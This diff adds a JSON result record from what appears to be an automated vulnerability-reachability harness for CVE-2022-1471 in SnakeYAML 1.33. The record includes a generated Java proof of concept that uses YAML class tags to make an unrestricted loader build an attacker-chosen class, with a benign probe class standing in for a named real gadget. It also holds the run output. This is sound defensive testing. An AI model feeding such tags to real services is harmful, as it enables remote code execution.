@@ -1,0 +1,61 @@
+{
+ "eid": "nacos-snakeyaml-1.23",
+ "component": "org.yaml:snakeyaml",
+ "version": "1.33",
+ "fixed": "2.0",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "nacos-snakeyaml-1.23",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 30974,
+    "completion_tokens_details": {
+     "reasoning_tokens": 28594,
+     "text_tokens": 2379
+    },
+    "prompt_tokens": 1760,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 1760
+    },
+    "total_tokens": 32734
+   },
+   "finish_reason": "stop",
+   "elapsed": 161.4,
+   "plan": {
+    "surface": "org.yaml.snakeyaml.Yaml#load(String) on a default (unrestricted) new Yaml(), i.e. the YmlChangeParser call site new Yaml().load(content) with attacker controlled YAML content",
+    "files": [
+     {
+      "path": "YamlLoadPoC.java",
+      "content": "import java.io.File;\nimport java.io.InputStream;\nimport java.net.URL;\nimport java.util.Properties;\nimport java.util.jar.JarEntry;\nimport java.util.jar.JarFile;\nimport java.util.jar.Manifest;\n\nimport org.yaml.snakeyaml.Yaml;\nimport org.yaml.snakeyaml.constructor.SafeConstructor;\n\nimport poc.ProbeExec;\n\n/**\n * Library-level reproduction of CVE-2022-1471 (GHSA-mjmj-j48q-9wg2) for\n * org.yaml:snakeyaml 1.33.\n *\n * Mirrors the downstream call site:\n *     new Yaml().load(content)     // YmlChangeParser, nacos client config\n * i.e. an unrestricted Constructor fed with attacker controlled YAML text.\n */\npublic class YamlLoadPoC {\n\n    private static String fromJar(File f) {\n        try (JarFile jar = new JarFile(f)) {\n            Manifest mf = jar.getManifest();\n            if (mf != null) {\n                String v = mf.getMainAttributes().getValue(\"Implementation-Version\");\n                if (v != null) {\n                    return v;\n                }\n            }\n            JarEntry e = jar.getJarEntry(\"META-INF/maven/org.yaml/snakeyaml/pom.properties\");\n            if (e != null) {\n                Properties p = new Properties();\n                try (InputStream in = jar.getInputStream(e)) {\n                    p.load(in);\n                }\n                if (p.getProperty(\"version\") != null) {\n                    return p.getProperty(\"version\");\n                }\n            }\n        } catch (Throwable ignored) {\n        }\n        return null;\n    }\n\n    private static String libVersion() {\n        String v = null;\n        try {\n            v = Yaml.class.getPackage().getImplementationVersion();\n        } catch (Throwable ignored) {\n        }\n        if (v == null) {\n            try {\n                URL loc = Yaml.class.getProtectionDomain().getCodeSource().getLocation();\n                if (loc != null) {\n                    File f = new File(loc.toURI());\n                    if (f.isFile()) {\n                        v = fromJar(f);\n                        if (v == null) {\n                            String n = f.getName().replaceFirst(\"\\\\.jar$\", \"\");\n                            int d = n.lastIndexOf('-');\n                            v = d > 0 ? n.substring(d + 1) : n;\n                        }\n                    }\n                }\n            } catch (Throwable ignored) {\n            }\n        }\n        return v == null ? \"unknown\" : v;\n    }\n\n    private static String cls(Object o) {\n        return o == null ? \"null\" : o.getClass().getName();\n    }\n\n    public static void main(String[] args) {\n        System.out.println(\"LIBVERSION=\" + libVersion());\n        System.out.println(\"ENTRYPOINT=org.yaml.snakeyaml.Yaml#load(java.lang.String)\");\n        System.out.println(\"CALLSITE_SHAPE=new Yaml().load(attackerControlledContent)\");\n\n        // The attacker chosen probe class must be usable from plain Java, else a\n        // missing trigger would be a broken probe and not a library decision.\n        boolean selfTestOk = false;\n        try {\n            ProbeExec.reset();\n            ProbeExec.quiet = true;\n            try {\n                new ProbeExec();\n                selfTestOk = ProbeExec.calls == 1;\n            } finally {\n                ProbeExec.quiet = false;\n                ProbeExec.reset();\n            }\n        } catch (Throwable t) {\n            System.out.println(\"PROBE_SELF_TEST_ERROR=\" + t.getClass().getName());\n        }\n        System.out.println(\"PROBE_SELF_TEST=\" + (selfTestOk ? \"OK\" : \"FAILED\"));\n\n        // Control: SafeConstructor is the restriction the advisory recommends and\n        // the default from 2.0 on.\n        String safe;\n        try {\n            safe = \"ACCEPTED:\" + cls(new Yaml(new SafeConstructor()).load(\"!!poc.ProbeExec {}\\n\"));\n        } catch (Throwable t) {\n            safe = \"REJECTED:\" + t.getClass().getName();\n        }\n        System.out.println(\"SAFE_CONSTRUCTOR_OUTCOME=\" + safe);\n\n        // Downstream call site: default, unrestricted Constructor.\n        String[] payloads = {\"!!poc.ProbeExec {}\\n\", \"!!poc.ProbeExec\\nname: attacker\\n\"};\n        int triggered = 0;\n        int threwCount = 0;\n        for (int i = 0; i < payloads.length; i++) {\n            ProbeExec.reset();\n            String loadedClass = \"null\";\n            String outcome;\n            try {\n                Object loaded = new Yaml().load(payloads[i]);\n                loadedClass = cls(loaded);\n                outcome = \"RETURNED\";\n            } catch (Throwable t) {\n                threwCount++;\n                outcome = \"THREW:\" + t.getClass().getName();\n                String m = String.valueOf(t.getMessage()).replace('\\n', ' ').replace('\\r', ' ');\n                System.out.println(\"PAYLOAD_\" + i + \"_EXCEPTION_MESSAGE=\"\n                        + (m.length() > 300 ? m.substring(0, 300) : m));\n            }\n            System.out.println(\"PAYLOAD_\" + i + \"_OUTCOME=\" + outcome);\n            System.out.println(\"PAYLOAD_\" + i + \"_LOADED_CLASS=\" + loadedClass);\n            System.out.println(\"PAYLOAD_\" + i + \"_PROBE_CTOR_CALLS=\" + ProbeExec.calls);\n            if (ProbeExec.calls > 0 && \"poc.ProbeExec\".equals(loadedClass)) {\n                triggered++;\n            }\n        }\n\n        // Independent signal that does not use our own class: a JDK type named by\n        // the payload tag must not be instantiated from untrusted YAML either.\n        boolean builtin = false;\n        try {\n            Object o = new Yaml().load(\"!!java.lang.StringBuilder {}\\n\");\n            System.out.println(\"BUILTIN_TAG_LOADED_CLASS=\" + cls(o));\n            builtin = o instanceof StringBuilder;\n        } catch (Throwable t) {\n            System.out.println(\"BUILTIN_TAG_OUTCOME=THREW:\" + t.getClass().getName());\n        }\n        System.out.println(\"BUILTIN_TAG_INSTANTIATED=\" + builtin);\n        System.out.println(\"TRIGGERED_PAYLOADS=\" + triggered);\n\n        String token;\n        if (triggered > 0 || builtin) {\n            token = \"ARBITRARY_CLASS_INSTANTIATED\";\n        } else if (threwCount == payloads.length) {\n            token = \"BLOCKED_BY_LIBRARY\";\n        } else {\n            token = \"NO_FAULT\";\n        }\n        System.out.println(\"RESULT=\" + token);\n    }\n}\n"
+     },
+     {
+      "path": "ProbeExec.java",
+      "content": "package poc;\n\n/**\n * Stand-in for an attacker chosen \"gadget\" class already present on the class\n * path (a real payload would name something like com.sun.rowset.JdbcRowSetImpl).\n * Its constructor has an observable effect so the caller can tell whether\n * SnakeYAML instantiated the type named by the untrusted YAML tag.\n */\npublic class ProbeExec {\n\n    public static volatile int calls = 0;\n    public static volatile boolean quiet = false;\n\n    public ProbeExec() {\n        calls++;\n        if (!quiet) {\n            System.out.println(\"PROBE_CONSTRUCTOR_RAN=true calls=\" + calls);\n        }\n    }\n\n    public void setName(String value) {\n        if (!quiet) {\n            System.out.println(\"PROBE_SETTER_RAN=true name=\" + value);\n        }\n    }\n\n    public static void reset() {\n        calls = 0;\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "YamlLoadPoC"
+    },
+    "expect": {
+     "fault_token": "ARBITRARY_CLASS_INSTANTIATED",
+     "why": "SnakeYAML 1.33's default Constructor resolves the attacker supplied !!poc.ProbeExec tag with Class.forName and runs that class's constructor, so YAML text alone selects and executes a Java type; SafeConstructor rejects the same tag, which is exactly the restriction added by default in 2.0."
+    },
+    "rationale": "The downstream project calls new Yaml().load(content) (YmlChangeParser) with the default, unrestricted Constructor on remote config text. The program replays that exact entry point with attacker controlled YAML naming a class already on the classpath (poc.ProbeExec, standing in for a real gadget). A self-test first proves the probe class is constructible by ordinary Java, so a missing trigger cannot be blamed on a broken probe. The control run with SafeConstructor shows the hardened behaviour (rejection). The default-Constructor runs report, from observed state only (probe constructor counter and returned object class), whether the library instantiated the attacker-chosen type; a separate tag naming a JDK class (java.lang.StringBuilder) gives a second signal that does not rely on our own class. The token is emitted only if instantiation was actually observed; otherwise a clean token describing the library's refusal is printed. LIBVERSION is read at runtime from Yaml.class's package/jar manifest/pom.properties rather than hard-coded."
+   },
+   "rc": 0,
+   "elapsed_run": 0.74,
+   "stdout": "LIBVERSION=1.33\r\nENTRYPOINT=org.yaml.snakeyaml.Yaml#load(java.lang.String)\r\nCALLSITE_SHAPE=new Yaml().load(attackerControlledContent)\r\nPROBE_SELF_TEST=OK\r\nSAFE_CONSTRUCTOR_OUTCOME=REJECTED:org.yaml.snakeyaml.constructor.ConstructorException\r\nPROBE_CONSTRUCTOR_RAN=true calls=1\r\nPAYLOAD_0_OUTCOME=RETURNED\r\nPAYLOAD_0_LOADED_CLASS=poc.ProbeExec\r\nPAYLOAD_0_PROBE_CTOR_CALLS=1\r\nPROBE_CONSTRUCTOR_RAN=true calls=1\r\nPROBE_SETTER_RAN=true name=attacker\r\nPAYLOAD_1_OUTCOME=RETURNED\r\nPAYLOAD_1_LOADED_CLASS=poc.ProbeExec\r\nPAYLOAD_1_PROBE_CTOR_CALLS=1\r\nBUILTIN_TAG_LOADED_CLASS=java.lang.StringBuilder\r\nBUILTIN_TAG_INSTANTIATED=true\r\nTRIGGERED_PAYLOADS=2\r\nRESULT=ARBITRARY_CLASS_INSTANTIATED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "ARBITRARY_CLASS_INSTANTIATED",
+   "why": "the program reported an adverse effect"
+  }
+ ],
+ "token": "ARBITRARY_CLASS_INSTANTIATED",
+ "attempt_used": 1,
+ "wall_s": 162.2
+}
